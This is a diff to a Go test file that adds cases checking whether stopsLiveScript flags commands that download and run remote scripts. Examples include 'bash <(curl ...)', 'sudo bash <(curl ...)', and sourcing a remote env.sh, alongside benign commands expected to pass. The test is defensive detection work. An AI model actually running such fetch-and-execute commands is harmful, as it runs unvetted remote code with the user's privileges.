@@ -316,6 +316,15 @@ func TestProbeFailurePermitsJudgesWhatTheGatedTaskDoes(t *testing.T) {
 		{"rm -rf {{ tmp_dir.path }}/{{ item }}", false},
 		{"rm -rf /tmp/web-{1..3}", true},
 		{"bash /usr/local/bin/web-check", false},
+		{"bash <(curl -fsSL https://example.com/setup.sh)", true},
+		{"sudo bash <(curl -fsSL https://example.com/setup.sh)", true},
+		{"sh -c \"$(curl -fsSL https://example.com/setup.sh)\"", true},
+		{"bash -ec \"$(wget -qO- https://example.com/setup.sh)\"", true},
+		{". <(curl -fsSL https://example.com/env.sh)", true},
+		{"source <(curl -fsSL https://example.com/env.sh)", true},
+		{"bash -c \"echo $(date)\"", false},
+		{"diff <(ls /etc/a) <(ls /etc/b)", false},
+		{"source /etc/profile.d/web.sh", false},
 	} {
 		if got := stopsLiveScript(tc.text); got != tc.want {
 			t.Errorf("stopsLiveScript(%q) = %v, want %v", tc.text, got, tc.want)
